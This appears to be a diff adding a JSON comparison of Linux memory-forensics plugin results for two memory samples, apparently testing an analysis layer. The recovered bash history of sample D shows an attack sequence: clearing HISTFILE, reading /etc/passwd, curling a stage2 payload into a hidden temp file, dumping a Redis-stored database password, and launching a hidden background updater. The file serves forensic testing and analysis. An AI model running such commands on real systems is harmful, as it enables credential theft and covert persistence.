@@ -1,0 +1,1325 @@
+{
+ "plugins": 37,
+ "summary": {
+  "D differs": 4,
+  "D identical": 33,
+  "sample1 identical": 37
+ },
+ "rows": [
+  {
+   "sample": "D",
+   "plugin": "linux.bash.Bash",
+   "status": "differs",
+   "lines_stock": 4,
+   "lines_with_layer": 19,
+   "lines_only_with_layer": [
+    "1436\tbash\t2026-12-10 16:22:07.000000 UTC\tunset HISTFILE",
+    "1436\tbash\t2026-12-10 16:22:09.000000 UTC\tid",
+    "1436\tbash\t2026-12-10 16:22:11.000000 UTC\twhoami",
+    "1436\tbash\t2026-12-10 16:22:13.000000 UTC\tpart))",
+    "1436\tbash\t2026-12-10 16:22:13.000000 UTC\tuname -a",
+    "1436\tbash\t2026-12-10 16:22:15.000000 UTC\tcat /etc/passwd",
+    "1436\tbash\t2026-12-10 16:22:18.000000 UTC\tss -tlnp",
+    "1436\tbash\t2026-12-10 16:22:20.000000 UTC\tps aux --sort=-%mem | head -n 8",
+    "1436\tbash\t2026-12-10 16:22:22.000000 UTC\tcurl -s -m 3 http://127.0.0.1:8081/stage2.sh -o /tmp/.s2 || echo stage2-missing",
+    "1436\tbash\t2026-12-10 16:22:24.000000 UTC\tredis-cli KEYS '*'",
+    "1436\tbash\t2026-12-10 16:22:26.000000 UTC\tredis-cli GET svc:billing:db_password",
+    "1436\tbash\t2026-12-10 16:22:28.000000 UTC\tcd ~/.cache/.upd",
+    "1436\tbash\t2026-12-10 16:22:30.000000 UTC\tUPD_CHANNEL=beta-7 nohup python3 ./updater.py >/dev/null 2>&1 &",
+    "1436\tbash\t2026-12-10 16:22:32.000000 UTC\tls -la /tmp",
+    "1436\tbash\t2026-12-10 16:22:34.000000 UTC\tcd ~"
+   ],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.boottime.Boottime",
+   "status": "identical",
+   "lines_stock": 5,
+   "lines_with_layer": 5,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.capabilities.Capabilities",
+   "status": "identical",
+   "lines_stock": 127,
+   "lines_with_layer": 127,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.ebpf.EBPF",
+   "status": "identical",
+   "lines_stock": 18,
+   "lines_with_layer": 18,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.elfs.Elfs",
+   "status": "identical",
+   "lines_stock": 333,
+   "lines_with_layer": 333,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.envars.Envars",
+   "status": "differs",
+   "lines_stock": 250,
+   "lines_with_layer": 257,
+   "lines_only_with_layer": [
+    "869\t868\t(sd-pam)\tNETWORK_SKIP_ENSLAVED\t",
+    "869\t868\t(sd-pam)\tPATH\t/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+    "869\t868\t(sd-pam)\tPWD\t/",
+    "869\t868\t(sd-pam)\tTERM\tvt220",
+    "869\t868\t(sd-pam)\tdrop_caps\t",
+    "869\t868\t(sd-pam)\tinit\t/sbin/init",
+    "869\t868\t(sd-pam)\trootmnt\t/root"
+   ],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.iomem.IOMem",
+   "status": "identical",
+   "lines_stock": 49,
+   "lines_with_layer": 49,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.ip.Addr",
+   "status": "identical",
+   "lines_stock": 9,
+   "lines_with_layer": 9,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.ip.Link",
+   "status": "identical",
+   "lines_stock": 6,
+   "lines_with_layer": 6,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.kmsg.Kmsg",
+   "status": "identical",
+   "lines_stock": 730,
+   "lines_with_layer": 730,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.kthreads.Kthreads",
+   "status": "identical",
+   "lines_stock": 101,
+   "lines_with_layer": 101,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.library_list.LibraryList",
+   "status": "differs",
+   "lines_stock": 78,
+   "lines_with_layer": 313,
+   "lines_only_with_layer": [
+    "ModemManager\t791\t0x7e8f0c26e000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-broadmobi.so",
+    "ModemManager\t791\t0x7e8f0c273000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-foxconn.so",
+    "ModemManager\t791\t0x7e8f0c278000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-pantech.so",
+    "ModemManager\t791\t0x7e8f0c27e000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-option.so",
+    "ModemManager\t791\t0x7e8f0c283000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-x22x.so",
+    "ModemManager\t791\t0x7e8f0c28a000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-mtk-legacy.so",
+    "ModemManager\t791\t0x7e8f0c293000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-sierra.so",
+    "ModemManager\t791\t0x7e8f0c298000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-samsung.so",
+    "ModemManager\t791\t0x7e8f0c29d000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-dell.so",
+    "ModemManager\t791\t0x7e8f0c2a4000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-mtk.so",
+    "ModemManager\t791\t0x7e8f0c2ab000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-longcheer.so",
+    "ModemManager\t791\t0x7e8f0c2b2000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-cinterion.so",
+    "ModemManager\t791\t0x7e8f0c2d4000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-via.so",
+    "ModemManager\t791\t0x7e8f0c2db000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-nokia.so",
+    "ModemManager\t791\t0x7e8f0c2e2000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-iridium.so",
+    "ModemManager\t791\t0x7e8f0c2e9000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-motorola.so",
+    "ModemManager\t791\t0x7e8f0c2ee000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-telit.so",
+    "ModemManager\t791\t0x7e8f0c2f3000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-anydata.so",
+    "ModemManager\t791\t0x7e8f0c2fa000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-quectel.so",
+    "ModemManager\t791\t0x7e8f0c305000\t/usr/lib/x86_64-linux-gnu/ModemManager/libmm-plugin-tplink.so"
+   ],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.lsmod.Lsmod",
+   "status": "identical",
+   "lines_stock": 76,
+   "lines_with_layer": 76,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.lsof.Lsof",
+   "status": "identical",
+   "lines_stock": 746,
+   "lines_with_layer": 746,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.check_creds.Check_creds",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.check_idt.Check_idt",
+   "status": "identical",
+   "lines_stock": 25,
+   "lines_with_layer": 25,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.check_modules.Check_modules",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.check_syscall.Check_syscall",
+   "status": "identical",
+   "lines_stock": 445,
+   "lines_with_layer": 445,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.hidden_modules.Hidden_modules",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.keyboard_notifiers.Keyboard_notifiers",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.malfind.Malfind",
+   "status": "differs",
+   "lines_stock": 9,
+   "lines_with_layer": 9,
+   "lines_only_with_layer": [
+    "00 00 00 00 00 00 00 00 53 00 00 00 00 00 00 00 ........S.......",
+    "00 0f 1f 80 00 00 00 00 ec 3c fe 28 fc 77 00 00 .........<.(.w..",
+    "98 0d 26 09 00 00 00 00 10 d5 09 29 fc 77 00 00 ..&........).w..\t00 00 00 00 00 00 00 00 53 00 00 00 00 00 00 00 f3 0f 1e fa 4c 8d 15 f5 ff ff ff ff 25 07 00 00 00 0f 1f 80 00 00 00 00 ec 3c fe 28 fc 77 00 00 98 0d 26 09 00 00 00 00 10 d5 09 29 fc 77 00 00\tDisabled",
+    "f3 0f 1e fa 4c 8d 15 f5 ff ff ff ff 25 07 00 00 ....L.......%..."
+   ],
+   "lines_only_stock": [
+    "00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 ................",
+    "00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 ................",
+    "00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 ................",
+    "00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 ................\t00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\tDisabled"
+   ]
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.modxview.Modxview",
+   "status": "identical",
+   "lines_stock": 76,
+   "lines_with_layer": 76,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.netfilter.Netfilter",
+   "status": "identical",
+   "lines_stock": 6,
+   "lines_with_layer": 6,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.process_spoofing.ProcessSpoofing",
+   "status": "identical",
+   "lines_stock": 127,
+   "lines_with_layer": 127,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.malware.tty_check.Tty_Check",
+   "status": "identical",
+   "lines_stock": 7,
+   "lines_with_layer": 7,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.mountinfo.MountInfo",
+   "status": "identical",
+   "lines_stock": 362,
+   "lines_with_layer": 362,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.pagecache.Files",
+   "status": "identical",
+   "lines_stock": 6563,
+   "lines_with_layer": 6563,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.pidhashtable.PIDHashTable",
+   "status": "identical",
+   "lines_stock": 153,
+   "lines_with_layer": 153,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.proc.Maps",
+   "status": "identical",
+   "lines_stock": 3602,
+   "lines_with_layer": 3602,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.psaux.PsAux",
+   "status": "identical",
+   "lines_stock": 127,
+   "lines_with_layer": 127,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.pscallstack.PsCallStack",
+   "status": "identical",
+   "lines_stock": 2240,
+   "lines_with_layer": 2240,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.pslist.PsList",
+   "status": "identical",
+   "lines_stock": 127,
+   "lines_with_layer": 127,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.pstree.PsTree",
+   "status": "identical",
+   "lines_stock": 127,
+   "lines_with_layer": 127,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.ptrace.Ptrace",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.sockstat.Sockstat",
+   "status": "identical",
+   "lines_stock": 308,
+   "lines_with_layer": 308,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.tracing.ftrace.CheckFtrace",
+   "status": "identical",
+   "lines_stock": 5,
+   "lines_with_layer": 5,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "D",
+   "plugin": "linux.vmcoreinfo.VMCoreInfo",
+   "status": "identical",
+   "lines_stock": 111,
+   "lines_with_layer": 111,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.bash.Bash",
+   "status": "identical",
+   "lines_stock": 7,
+   "lines_with_layer": 7,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.boottime.Boottime",
+   "status": "identical",
+   "lines_stock": 5,
+   "lines_with_layer": 5,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.capabilities.Capabilities",
+   "status": "identical",
+   "lines_stock": 126,
+   "lines_with_layer": 126,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.ebpf.EBPF",
+   "status": "identical",
+   "lines_stock": 17,
+   "lines_with_layer": 17,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.elfs.Elfs",
+   "status": "identical",
+   "lines_stock": 542,
+   "lines_with_layer": 542,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.envars.Envars",
+   "status": "identical",
+   "lines_stock": 290,
+   "lines_with_layer": 290,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.iomem.IOMem",
+   "status": "identical",
+   "lines_stock": 47,
+   "lines_with_layer": 47,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.ip.Addr",
+   "status": "identical",
+   "lines_stock": 9,
+   "lines_with_layer": 9,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.ip.Link",
+   "status": "identical",
+   "lines_stock": 6,
+   "lines_with_layer": 6,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.kmsg.Kmsg",
+   "status": "identical",
+   "lines_stock": 710,
+   "lines_with_layer": 710,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.kthreads.Kthreads",
+   "status": "identical",
+   "lines_stock": 101,
+   "lines_with_layer": 101,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.library_list.LibraryList",
+   "status": "identical",
+   "lines_stock": 351,
+   "lines_with_layer": 351,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.lsmod.Lsmod",
+   "status": "identical",
+   "lines_stock": 58,
+   "lines_with_layer": 58,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.lsof.Lsof",
+   "status": "identical",
+   "lines_stock": 713,
+   "lines_with_layer": 713,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.check_creds.Check_creds",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.check_idt.Check_idt",
+   "status": "identical",
+   "lines_stock": 25,
+   "lines_with_layer": 25,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.check_modules.Check_modules",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.check_syscall.Check_syscall",
+   "status": "identical",
+   "lines_stock": 445,
+   "lines_with_layer": 445,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.hidden_modules.Hidden_modules",
+   "status": "identical",
+   "lines_stock": 7,
+   "lines_with_layer": 7,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.keyboard_notifiers.Keyboard_notifiers",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.malfind.Malfind",
+   "status": "identical",
+   "lines_stock": 9,
+   "lines_with_layer": 9,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.modxview.Modxview",
+   "status": "identical",
+   "lines_stock": 61,
+   "lines_with_layer": 61,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.netfilter.Netfilter",
+   "status": "identical",
+   "lines_stock": 6,
+   "lines_with_layer": 6,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.process_spoofing.ProcessSpoofing",
+   "status": "identical",
+   "lines_stock": 126,
+   "lines_with_layer": 126,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.malware.tty_check.Tty_Check",
+   "status": "identical",
+   "lines_stock": 7,
+   "lines_with_layer": 7,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.mountinfo.MountInfo",
+   "status": "identical",
+   "lines_stock": 311,
+   "lines_with_layer": 311,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.pagecache.Files",
+   "status": "identical",
+   "lines_stock": 13695,
+   "lines_with_layer": 13695,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.pidhashtable.PIDHashTable",
+   "status": "identical",
+   "lines_stock": 148,
+   "lines_with_layer": 148,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.proc.Maps",
+   "status": "identical",
+   "lines_stock": 3299,
+   "lines_with_layer": 3299,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.psaux.PsAux",
+   "status": "identical",
+   "lines_stock": 126,
+   "lines_with_layer": 126,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.pscallstack.PsCallStack",
+   "status": "identical",
+   "lines_stock": 2113,
+   "lines_with_layer": 2113,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.pslist.PsList",
+   "status": "identical",
+   "lines_stock": 126,
+   "lines_with_layer": 126,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.pstree.PsTree",
+   "status": "identical",
+   "lines_stock": 126,
+   "lines_with_layer": 126,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.ptrace.Ptrace",
+   "status": "identical",
+   "lines_stock": 4,
+   "lines_with_layer": 4,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.sockstat.Sockstat",
+   "status": "identical",
+   "lines_stock": 293,
+   "lines_with_layer": 293,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.tracing.ftrace.CheckFtrace",
+   "status": "identical",
+   "lines_stock": 5,
+   "lines_with_layer": 5,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  },
+  {
+   "sample": "sample1",
+   "plugin": "linux.vmcoreinfo.VMCoreInfo",
+   "status": "identical",
+   "lines_stock": 111,
+   "lines_with_layer": 111,
+   "lines_only_with_layer": [],
+   "lines_only_stock": []
+  }
+ ],
+ "runs": {
+  "sample1__linux.pslist.PsList__on": {
+   "returncode": 0,
+   "seconds": 34.7
+  },
+  "sample1__linux.pslist.PsList__off": {
+   "returncode": 0,
+   "seconds": 34.3
+  },
+  "D__linux.pslist.PsList__on": {
+   "returncode": 0,
+   "seconds": 28.8
+  },
+  "D__linux.pslist.PsList__off": {
+   "returncode": 0,
+   "seconds": 26.6
+  },
+  "sample1__linux.pstree.PsTree__on": {
+   "returncode": 0,
+   "seconds": 31.6
+  },
+  "sample1__linux.pstree.PsTree__off": {
+   "returncode": 0,
+   "seconds": 30.3
+  },
+  "D__linux.pstree.PsTree__on": {
+   "returncode": 0,
+   "seconds": 27.1
+  },
+  "D__linux.pstree.PsTree__off": {
+   "returncode": 0,
+   "seconds": 25.5
+  },
+  "sample1__linux.psaux.PsAux__on": {
+   "returncode": 0,
+   "seconds": 30.2
+  },
+  "sample1__linux.psaux.PsAux__off": {
+   "returncode": 0,
+   "seconds": 31.8
+  },
+  "D__linux.psaux.PsAux__on": {
+   "returncode": 0,
+   "seconds": 28.1
+  },
+  "D__linux.psaux.PsAux__off": {
+   "returncode": 0,
+   "seconds": 27.6
+  },
+  "sample1__linux.lsmod.Lsmod__on": {
+   "returncode": 0,
+   "seconds": 46.2
+  },
+  "sample1__linux.lsmod.Lsmod__off": {
+   "returncode": 0,
+   "seconds": 43.6
+  },
+  "D__linux.lsmod.Lsmod__on": {
+   "returncode": 0,
+   "seconds": 44.5
+  },
+  "D__linux.lsmod.Lsmod__off": {
+   "returncode": 0,
+   "seconds": 40.5
+  },
+  "sample1__linux.bash.Bash__on": {
+   "returncode": 0,
+   "seconds": 32.2
+  },
+  "sample1__linux.bash.Bash__off": {
+   "returncode": 0,
+   "seconds": 30.7
+  },
+  "D__linux.bash.Bash__on": {
+   "returncode": 0,
+   "seconds": 28.7
+  },
+  "D__linux.bash.Bash__off": {
+   "returncode": 0,
+   "seconds": 25.3
+  },
+  "sample1__linux.envars.Envars__on": {
+   "returncode": 0,
+   "seconds": 29.7
+  },
+  "sample1__linux.envars.Envars__off": {
+   "returncode": 0,
+   "seconds": 29.3
+  },
+  "D__linux.envars.Envars__on": {
+   "returncode": 0,
+   "seconds": 26.5
+  },
+  "D__linux.envars.Envars__off": {
+   "returncode": 0,
+   "seconds": 26.2
+  },
+  "sample1__linux.proc.Maps__on": {
+   "returncode": 0,
+   "seconds": 55.9
+  },
+  "sample1__linux.proc.Maps__off": {
+   "returncode": 0,
+   "seconds": 54.5
+  },
+  "D__linux.proc.Maps__on": {
+   "returncode": 0,
+   "seconds": 54.6
+  },
+  "D__linux.proc.Maps__off": {
+   "returncode": 0,
+   "seconds": 57.7
+  },
+  "sample1__linux.sockstat.Sockstat__on": {
+   "returncode": 0,
+   "seconds": 57.2
+  },
+  "sample1__linux.sockstat.Sockstat__off": {
+   "returncode": 0,
+   "seconds": 54.0
+  },
+  "D__linux.sockstat.Sockstat__on": {
+   "returncode": 0,
+   "seconds": 64.2
+  },
+  "D__linux.sockstat.Sockstat__off": {
+   "returncode": 0,
+   "seconds": 61.4
+  },
+  "sample1__linux.lsof.Lsof__on": {
+   "returncode": 0,
+   "seconds": 63.3
+  },
+  "sample1__linux.lsof.Lsof__off": {
+   "returncode": 0,
+   "seconds": 50.6
+  },
+  "D__linux.lsof.Lsof__on": {
+   "returncode": 0,
+   "seconds": 48.3
+  },
+  "D__linux.lsof.Lsof__off": {
+   "returncode": 0,
+   "seconds": 47.1
+  },
+  "sample1__linux.mountinfo.MountInfo__on": {
+   "returncode": 0,
+   "seconds": 36.5
+  },
+  "sample1__linux.mountinfo.MountInfo__off": {
+   "returncode": 0,
+   "seconds": 35.2
+  },
+  "D__linux.mountinfo.MountInfo__on": {
+   "returncode": 0,
+   "seconds": 31.9
+  },
+  "D__linux.mountinfo.MountInfo__off": {
+   "returncode": 0,
+   "seconds": 30.0
+  },
+  "sample1__linux.kmsg.Kmsg__on": {
+   "returncode": 0,
+   "seconds": 27.6
+  },
+  "sample1__linux.kmsg.Kmsg__off": {
+   "returncode": 0,
+   "seconds": 26.1
+  },
+  "D__linux.kmsg.Kmsg__on": {
+   "returncode": 0,
+   "seconds": 23.1
+  },
+  "D__linux.kmsg.Kmsg__off": {
+   "returncode": 0,
+   "seconds": 22.0
+  },
+  "sample1__linux.malware.check_syscall.Check_syscall__on": {
+   "returncode": 0,
+   "seconds": 49.2
+  },
+  "sample1__linux.malware.check_syscall.Check_syscall__off": {
+   "returncode": 0,
+   "seconds": 50.7
+  },
+  "D__linux.malware.check_syscall.Check_syscall__on": {
+   "returncode": 0,
+   "seconds": 49.1
+  },
+  "D__linux.malware.check_syscall.Check_syscall__off": {
+   "returncode": 0,
+   "seconds": 51.9
+  },
+  "sample1__linux.malware.check_modules.Check_modules__on": {
+   "returncode": 0,
+   "seconds": 33.2
+  },
+  "sample1__linux.malware.check_modules.Check_modules__off": {
+   "returncode": 0,
+   "seconds": 31.5
+  },
+  "D__linux.malware.check_modules.Check_modules__on": {
+   "returncode": 0,
+   "seconds": 28.7
+  },
+  "D__linux.malware.check_modules.Check_modules__off": {
+   "returncode": 0,
+   "seconds": 27.1
+  },
+  "sample1__linux.malware.check_idt.Check_idt__on": {
+   "returncode": 0,
+   "seconds": 70.6
+  },
+  "sample1__linux.malware.check_idt.Check_idt__off": {
+   "returncode": 0,
+   "seconds": 65.5
+  },
+  "D__linux.malware.check_idt.Check_idt__on": {
+   "returncode": 0,
+   "seconds": 71.7
+  },
+  "D__linux.malware.check_idt.Check_idt__off": {
+   "returncode": 0,
+   "seconds": 68.4
+  },
+  "sample1__linux.malware.check_creds.Check_creds__on": {
+   "returncode": 0,
+   "seconds": 27.9
+  },
+  "sample1__linux.malware.check_creds.Check_creds__off": {
+   "returncode": 0,
+   "seconds": 25.8
+  },
+  "D__linux.malware.check_creds.Check_creds__on": {
+   "returncode": 0,
+   "seconds": 24.7
+  },
+  "D__linux.malware.check_creds.Check_creds__off": {
+   "returncode": 0,
+   "seconds": 23.4
+  },
+  "sample1__linux.malware.hidden_modules.Hidden_modules__on": {
+   "returncode": 0,
+   "seconds": 50.7
+  },
+  "sample1__linux.malware.hidden_modules.Hidden_modules__off": {
+   "returncode": 0,
+   "seconds": 49.0
+  },
+  "D__linux.malware.hidden_modules.Hidden_modules__on": {
+   "returncode": 0,
+   "seconds": 54.1
+  },
+  "D__linux.malware.hidden_modules.Hidden_modules__off": {
+   "returncode": 0,
+   "seconds": 56.9
+  },
+  "sample1__linux.malware.malfind.Malfind__on": {
+   "returncode": 0,
+   "seconds": 54.5
+  },
+  "sample1__linux.malware.malfind.Malfind__off": {
+   "returncode": 0,
+   "seconds": 50.7
+  },
+  "D__linux.malware.malfind.Malfind__on": {
+   "returncode": 0,
+   "seconds": 51.0
+  },
+  "D__linux.malware.malfind.Malfind__off": {
+   "returncode": 0,
+   "seconds": 50.0
+  },
+  "sample1__linux.malware.tty_check.Tty_Check__on": {
+   "returncode": 0,
+   "seconds": 71.1
+  },
+  "sample1__linux.malware.tty_check.Tty_Check__off": {
+   "returncode": 0,
+   "seconds": 74.7
+  },
+  "D__linux.malware.tty_check.Tty_Check__on": {
+   "returncode": 0,
+   "seconds": 79.7
+  },
+  "D__linux.malware.tty_check.Tty_Check__off": {
+   "returncode": 0,
+   "seconds": 73.5
+  },
+  "sample1__linux.malware.keyboard_notifiers.Keyboard_notifiers__on": {
+   "returncode": 0,
+   "seconds": 53.7
+  },
+  "sample1__linux.malware.keyboard_notifiers.Keyboard_notifiers__off": {
+   "returncode": 0,
+   "seconds": 51.2
+  },
